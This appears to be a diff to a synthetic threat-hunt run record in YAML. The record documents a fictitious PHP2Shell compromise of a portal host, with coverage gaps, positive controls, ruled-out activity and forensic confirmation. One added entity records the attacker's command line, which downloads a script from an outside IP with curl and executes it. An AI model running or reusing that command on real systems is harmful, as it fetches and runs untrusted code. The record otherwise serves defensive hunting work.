@@ -1,7 +1,7 @@
-# SYNTHETIC EXAMPLE - Hunt-as-Code schema v0.2. No real hunt was performed.
+# SYNTHETIC EXAMPLE - Hunt-as-Code schema v0.3. No real hunt was performed.
 # Organisation, hosts, tickets, cases and IDs are fictitious; IPs use RFC 5737 ranges.
 # Fields after 'metrics' (escalation_outcomes, grading) were appended after completion.
-schema_version: 0.2.0
+schema_version: 0.3.0
 kind: hunt_run
 id: run-01M8NGKTR0VTR5V2XBWQJZBQAT
 title: PHP2Shell exploitation of internet-facing PHP web servers - run 1
@@ -27,7 +27,9 @@ relationships:
 hunt_ref: {id: hunt-01M8K96NR073XRWWKKD7PR53DW, version: 1.1.0}
 intake:
   request_ref: null
-  scheduled_slot: {date: 2026-11-30, peak_type: hypothesis}
+  scheduled_slot:
+    date: 2026-11-30
+    peak_type: hypothesis
   priority:
     score: 0.58
     components:
@@ -64,8 +66,12 @@ scope_resolved:
     hosts: 4
     host_pattern: web-b-05..08
 lookback:
-  intended: {start: !!timestamp '2026-09-21T00:00:00Z', end: !!timestamp '2026-11-30T06:00:00Z'}
-  achieved: {start: !!timestamp '2026-09-21T00:00:00Z', end: !!timestamp '2026-11-30T06:00:00Z'}
+  intended:
+    start: 2026-09-21T00:00:00Z
+    end: 2026-11-30T06:00:00Z
+  achieved:
+    start: 2026-09-21T00:00:00Z
+    end: 2026-11-30T06:00:00Z
   achieved_by_segment:
   - {segment: app-a, endpoint: full, web_access: full}
   - {segment: app-b-sensor, endpoint: full, web_access: none}
@@ -80,22 +86,40 @@ prepare:
   - dataset: ds-01M6ADJVM0M7RD7W3B54Y0PBD8
     status: degraded
     note: Customer Portal only
-  endpoint_coverage:
+  coverage:
+  - entity_type: host
+    data_type: endpoint
     expected: 23
     reporting: 19
     missing: [web-b-05, web-b-06, web-b-07, web-b-08]
+  - entity_type: host
+    data_type: web_access
+    expected: 23
+    reporting: 15
+    missing:
+    - web-b-01
+    - web-b-02
+    - web-b-03
+    - web-b-04
+    - web-b-05
+    - web-b-06
+    - web-b-07
+    - web-b-08
 execution:
   iterations: 3
   queries:
   - query_id: q-p01
     definition_version: 1.1.0
     language: kql
+    template_sha256: b93167874aeea3bcdd303dbd9549cc9663871a8104f1f0c7a4affc0f3e0bea05
     executed_query_sha256: 0bcc3b614caa5ad71205cb25647960a8130529bf7bf86dc7899ccb993abfb64a
     parameters_used: {host_list: scope_resolved.hosts (23)}
     dry_run: {status: ok, fixer_attempts: 0}
     slices:
     - store: recent
-      window: {start: !!timestamp '2026-11-23T06:02:00Z', end: !!timestamp '2026-11-30T06:02:00Z'}
+      window:
+        start: 2026-11-23T06:02:00Z
+        end: 2026-11-30T06:02:00Z
       status: ok
       row_count: 19
       partial: false
@@ -103,6 +127,7 @@ execution:
   - query_id: q-01
     definition_version: 1.1.0
     language: kql
+    template_sha256: 5534b679a31ebfc2abfc30ae3d0d87411b655583e2b59156fad80d7d2ca25626
     executed_query_sha256: 18487359afb5133822acae261c5a9c39c93dc13f80f5bcfaa5bfef652854d314
     parameters_used:
       window_start: 2026-09-21T00:00:00Z
@@ -111,13 +136,17 @@ execution:
     dry_run: {status: ok, fixer_attempts: 0}
     slices:
     - store: recent
-      window: {start: !!timestamp '2026-10-31T06:31:00Z', end: !!timestamp '2026-11-30T06:31:00Z'}
+      window:
+        start: 2026-10-31T06:31:00Z
+        end: 2026-11-30T06:31:00Z
       status: ok
       row_count: 9
       partial: false
       duration_ms: 18400
     - store: retained
-      window: {start: !!timestamp '2026-09-21T00:00:00Z', end: !!timestamp '2026-10-31T06:31:00Z'}
+      window:
+        start: 2026-09-21T00:00:00Z
+        end: 2026-10-31T06:31:00Z
       status: ok
       row_count: 4
       partial: false
@@ -125,6 +154,7 @@ execution:
   - query_id: q-02
     definition_version: 1.1.0
     language: kql
+    template_sha256: dae8b63635aace1c60096027243d8faa09696b5808dbe1a367027bc9457eb682
     executed_query_sha256: b64f001822a24622ea8166feb73ffad90f3ee4dc6b2758f7205fa6b24958c8fb
     parameters_used:
       window_start: 2026-09-21T00:00:00Z
@@ -143,7 +173,9 @@ execution:
         scope_diff_check: pass
     slices:
     - store: retained
-      window: {start: !!timestamp '2026-09-21T00:00:00Z', end: !!timestamp '2026-11-30T06:31:00Z'}
+      window:
+        start: 2026-09-21T00:00:00Z
+        end: 2026-11-30T06:31:00Z
       status: ok
       row_count: 22
       partial: false
@@ -151,6 +183,7 @@ execution:
   - query_id: q-03
     definition_version: 1.1.0
     language: kql
+    template_sha256: 0dac4358d8ea15771ea99f201c5d977934f3efb1b2b16ec9e54f7985d386b372
     executed_query_sha256: ed970181fbd663ea5d9e100be6e24a44c34de9102edc604028d335842d366846
     parameters_used:
       window_start: 2026-09-21T00:00:00Z
@@ -159,13 +192,17 @@ execution:
     dry_run: {status: ok, fixer_attempts: 0}
     slices:
     - store: recent
-      window: {start: !!timestamp '2026-10-31T06:31:00Z', end: !!timestamp '2026-11-30T06:31:00Z'}
+      window:
+        start: 2026-10-31T06:31:00Z
+        end: 2026-11-30T06:31:00Z
       status: ok
       row_count: 1
       partial: false
       duration_ms: 22100
     - store: retained
-      window: {start: !!timestamp '2026-09-21T00:00:00Z', end: !!timestamp '2026-10-31T06:31:00Z'}
+      window:
+        start: 2026-09-21T00:00:00Z
+        end: 2026-10-31T06:31:00Z
       status: ok
       row_count: 0
       partial: false
@@ -173,6 +210,7 @@ execution:
   - query_id: q-04
     definition_version: 1.1.0
     language: kql
+    template_sha256: 8e58529c244c4cc72c2705cd359566339799747e12c81a27539ac00b010b9f8e
     executed_query_sha256: 11ce932cd13c2d96bc191f7a54a1f592877d0edd2828e9f288b468bbd1648129
     parameters_used:
       window_start: 2026-11-14T00:00:00Z
@@ -181,11 +219,87 @@ execution:
     dry_run: {status: ok, fixer_attempts: 0}
     slices:
     - store: recent
-      window: {start: !!timestamp '2026-11-14T00:00:00Z', end: !!timestamp '2026-11-30T06:31:00Z'}
+      window:
+        start: 2026-11-14T00:00:00Z
+        end: 2026-11-30T06:31:00Z
       status: ok
       row_count: 2
       partial: false
       duration_ms: 9800
+  positive_controls:
+  - query_id: q-01
+    method: replay
+    ref: case-mgmt:emulation-php2shell-01
+    planted: 5
+    matched: 4
+    status: partial
+    reason: The miss used a php-cgi parent, which q-01 does not list
+  - query_id: q-02
+    method: reference_dataset
+    ref: case-mgmt:reference-php2shell-scans
+    planted: 6
+    matched: 6
+    status: pass
+  - query_id: q-03
+    method: synthetic
+    ref: case-mgmt:emulation-php2shell-01
+    planted: 4
+    matched: 4
+    status: pass
+assessment:
+  pod:
+  - segment: {entity_type: host, data_type: endpoint}
+    coverage: {reporting: 19, expected: 23}
+    recall: {matched: 4, planted: 5}
+    pod: 0.66
+  - segment: {entity_type: host, data_type: web_access}
+    coverage: {reporting: 15, expected: 23}
+    recall: {matched: 6, planted: 6}
+    pod: 0.65
+  detection_goal_met: false
+deviations:
+- query_id: q-02
+  at: 2026-11-30T07:18:00Z
+  change: Renamed column ClientIP to ClientIp
+  reason: Dry run failed on an unknown column name
+  after_seeing_results: false
+  diff_labels: []
+  narrowing: false
+ruled_out:
+- id: rul-01M8NSRSR0Z01KTZ4YRW41ND2D
+  subject:
+    entities:
+    - type: host
+      identifiers: {hostname: web-a-03}
+      strength: weak
+      role: deploy_target
+      trust: trusted
+    - type: host
+      identifiers: {hostname: web-a-11}
+      strength: weak
+      role: deploy_target
+      trust: trusted
+  verdict: benign
+  reason: Eleven PHP-to-bash executions ran only the deployment hook and match approved change records.
+  alternative_ref: alt-1
+  query_refs: [q-01]
+- id: rul-01M8NSTMB02Y2K3SAN9TYRXJD1
+  subject:
+    entities:
+    - type: host
+      identifiers: {hostname: web-a-12}
+      strength: weak
+      role: target
+      trust: trusted
+  verdict: attempted_not_vulnerable
+  reason: A scanner burst on 2026-11-26 reached web-a-12 with no child processes or file writes afterwards.
+  control:
+    name: Patched PHP build
+    verified_by: Asset inventory shows the fixed build on web-a-12 from 2026-10-24
+  alternative_ref: alt-2
+  query_refs: [q-02, q-01]
+analysis_protocol: {context_exposure: after_rows, judge: agent}
+stopped_by: futility
 outcome:
   result: confirmed
   summary: 'One Customer Portal host (web-a-07) shows a likely PHP2Shell exploitation on 2026-11-14: a
@@ -193,33 +307,65 @@ outcome:
     IP, which kept connecting to a second public IP up to the run. Separately, six scanner IPs probed
     the portal without follow-on activity, and one source sent text aimed at an AI analyst. Eleven PHP-to-bash
     executions on web-a-03 and web-a-11 matched approved change tickets.'
+  assurance: limited
+  likelihood: almost_certain
   confidence:
-    composite: 0.86
-    components:
-      model: 0.9
-      schema_valid: 1.0
-      data_quality: 0.83
-      corroboration: 1.0
-      injection_flags: 1
+    level: high
+    basis: Incident response confirmed the implant on web-a-07 by disk forensics; the hunt itself reached
+      19 of 23 hosts.
+  statement: Based on the procedures performed, web-a-07 was compromised through PHP2Shell on 2026-11-14.
+    No other compromise was found on the 19 hosts with endpoint telemetry. Four Partner API hosts were
+    not covered. Detection probability was 0.66 for endpoint telemetry and 0.65 for web access logs, against
+    a goal of 0.8, so the goal was not met.
 findings:
 - id: fnd-01M8NR5H400TPRACYAD2SY2TK9
-  class: likely_malicious
+  class: confirmed_malicious
   notability:
-    score: 0.73
-    components: {k: 0.7, d: 0.6, a: 0.7, r: 1.0, m: 0.9}
+    score: 0.83
+    components: {k: 1.0, d: 0.6, a: 0.7, r: 1.0, m: 0.9}
   decision: escalated
   entities:
   - type: host
-    id: web-a-07.prod.example.internal
+    identifiers: {hostname: web-a-07, dns_domain: prod.example.internal}
+    strength: strong
     role: victim
     trust: trusted
-  - {type: ip, id: 198.51.100.23, role: attacker_source, trust: untrusted}
-  - {type: ip, id: 203.0.113.47, role: payload_host, trust: untrusted}
-  - {type: ip, id: 203.0.113.52, role: c2_candidate, trust: untrusted}
-  - type: file_hash
-    id: c5a1d7caafa82b56f9fa10c331a39a343676120df864bc0261cc230269ad23f7
+  - type: process
+    identifiers:
+      host: web-a-07.prod.example.internal
+      process_id: 48213
+      creation_time: '2026-11-14T03:12:19Z'
+      command_line: sh -c curl -fsSL http://203.0.113.47/k.sh -o /tmp/.kx && chmod +x /tmp/.kx && /tmp/.kx
+    strength: strong
+    role: payload_launcher
+    trust: untrusted
+  - type: file
+    identifiers: {directory: /tmp, name: .kx, host: web-a-07.prod.example.internal}
+    strength: strong
     role: dropped_file
     trust: untrusted
+  - type: file_hash
+    identifiers:
+      algorithm: SHA256
+      value: c5a1d7caafa82b56f9fa10c331a39a343676120df864bc0261cc230269ad23f7
+    strength: strong
+    role: dropped_file
+    trust: trusted
+  - type: ip
+    identifiers: {address: 198.51.100.23, scope: global}
+    strength: strong
+    role: attacker_source
+    trust: trusted
+  - type: ip
+    identifiers: {address: 203.0.113.47, scope: global}
+    strength: strong
+    role: payload_host
+    trust: trusted
+  - type: ip
+    identifiers: {address: 203.0.113.52, scope: global}
+    strength: strong
+    role: c2_candidate
+    trust: trusted
   first_seen: 2026-11-14T03:10:41Z
   last_seen: 2026-11-30T05:58:00Z
   evidence:
@@ -230,6 +376,13 @@ findings:
       a file to /tmp with curl and ran it. The file then made recurring outbound connections to a second
       public IP until the run.
   escalation_ref: case-mgmt:4821
+  confirmation:
+    method: host_forensics
+    produced_by: ir-team
+    attested_by: human/ir-lead-1
+    detail: Disk image of web-a-07 shows /tmp/.kx with the recorded hash and a cron entry relaunching
+      it; the binary beacons to 203.0.113.52.
+    at: 2026-11-30T09:05:00Z
 - id: fnd-01M8NSFMS0G1MHHJR6FQ85PMRQ
   class: injection_attempt
   notability:
@@ -237,7 +390,11 @@ findings:
     components: {k: 0.8, d: 0.5, a: 0.7, r: 0.5, m: 0.3}
   decision: escalated
   entities:
-  - {type: ip, id: 198.51.100.89, role: attacker_source, trust: untrusted}
+  - type: ip
+    identifiers: {address: 198.51.100.89, scope: global}
+    strength: strong
+    role: attacker_source
+    trust: trusted
   first_seen: 2026-11-21T14:02:11Z
   last_seen: 2026-11-21T14:09:47Z
   evidence:
@@ -255,8 +412,16 @@ finding_groups:
   findings: 6
   sources: 6
   entities:
-  - {type: ip, id: 198.51.100.0/24 (4 addresses), trust: untrusted}
-  - {type: ip, id: 192.0.2.0/24 (2 addresses), trust: untrusted}
+  - type: network_range
+    identifiers: {cidr: 198.51.100.0/24, scope: global}
+    strength: strong
+    role: scanner_sources
+    trust: trusted
+  - type: network_range
+    identifiers: {cidr: 192.0.2.0/24, scope: global}
+    strength: strong
+    role: scanner_sources
+    trust: trusted
   first_seen: 2026-10-22T01:14:00Z
   last_seen: 2026-11-26T19:02:00Z
   score: 0.49
@@ -408,8 +573,10 @@ follow_ups:
   reason: Dry run failed on an unknown column; fixed for this run only
   proposed_version: 1.1.1
 - type: new_hunt
+  source: agent
   summary: Hunt the estate for the beacon pattern seen to 203.0.113.52, beyond PHP hosts.
 - type: re_hunt
+  source: agent
   summary: Re-run against the Partner API once gap-01M8NHREM0G2E5SDECKHFWNARS and gap-01M8NHT9701HV4J6EJ0YK9FVY7
     are resolved.
 metrics: {hours_from_patch_release_to_completion: 969.7, analyst_minutes: 34}
